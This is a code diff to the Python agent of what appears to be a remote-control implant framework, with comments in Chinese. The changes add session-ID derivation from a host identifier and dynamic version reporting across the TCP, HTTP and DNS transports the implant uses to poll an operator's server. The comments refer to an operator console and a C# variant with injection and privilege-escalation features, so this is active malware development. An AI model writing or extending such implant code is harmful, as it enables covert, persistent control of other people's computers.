@@ -46,11 +46,12 @@ import tempfile
 import threading
 import time
 
+from .. import __version__
 from ..common.protocol import (Handshake, MSG_ERROR, MSG_PING,
                                MSG_POLL, MSG_PONG, MSG_REGISTER, MSG_REGISTER_ACK,
                                MSG_RELAY, MSG_RESULT, MSG_STREAM, MSG_TASK, FrameReader,
                                ProtocolError, derive_host_uid, derive_psk, envelope,
-                               parse_envelope, session_id_for)
+                               parse_envelope, session_id_for, session_id_for_host)
 from ..common.purecrypto import AEADError
 from . import ops
 
@@ -298,7 +299,7 @@ class TcpTransport(Transport):
         self.channel = Handshake.client_finish(
             server_pub, c_priv, c_nonce, c_pub, ack, self.psk,
             ver=Handshake.peek_version(hello))
-        self.session_id = session_id_for(self.build_id)
+        self.session_id = _client_sid(self.build_id)
 
     def _recv_exact(self, n):
         buf = b""
@@ -416,7 +417,7 @@ class HttpTransport(Transport):
         self.channel = Handshake.client_finish(
             server_pub, c_priv, c_nonce, c_pub, ack, self.psk,
             ver=Handshake.peek_version(hello))
-        self.session_id = session_id_for(self.build_id)
+        self.session_id = _client_sid(self.build_id)
 
     def roundtrip(self, payload: bytes) -> list:
         blob = self.channel.seal(payload)
@@ -459,7 +460,7 @@ class DnsTransport(Transport):
         self.domain = (cfg.get("dns_domain") or "cdn.example.com").lower().strip(".")
         self.resolver = cfg.get("resolver") or cfg.get("host") or "8.8.8.8"
         self.resolver_port = int(cfg.get("resolver_port") or 53)
-        self.sid = session_id_for(self.build_id)
+        self.sid = _client_sid(self.build_id)
         self._lock = threading.Lock()
 
     # --------------------------------------------------------- 底层查询 --
@@ -1206,7 +1207,9 @@ class Agent:
             "sleep": self.sleep,
             "jitter": self.jitter,
             "parent": self.cfg.get("parent", ""),
-            "ver": "1.0.0",
+            # 版本号只维护 yitian/__init__.py 一处；这里原先写死 1.0.0，
+            # 发版时漏改，Linux 会话在分控里一直显示旧版本。
+            "ver": "%s-py" % __version__,
             # 上报载荷轨。C# 版注册包里带 "cs"，这里补上 "py"。
             # 图形界面靠这个字段决定哪些命令按钮该亮——Python 轨没有
             # 内核层、注入、提权那一套，不分轨的话操作员会一直点到
@@ -1653,6 +1656,19 @@ class Agent:
 
 # ============================================================ 辅助函数 ====
 _HOST_UID = [None]
+
+
+def _client_sid(build_id):
+    """HTTP/DNS 植入体自报的会话名：有 host_uid 走第三档，否则退回第一档。
+
+    服务端握手建会话时按同一规则派生会话 id（v3 客户端用 host_uid 派生），
+    两边必须一致，否则植入体轮询时带的 X-Yj-Session / DNS 前缀对不上号，
+    表现是握手成功、上线成功，之后每条命令都超时。
+    """
+    uid = _host_uid()
+    if uid:
+        return session_id_for_host(build_id, uid)
+    return session_id_for(build_id)
 
 
 def _host_uid():
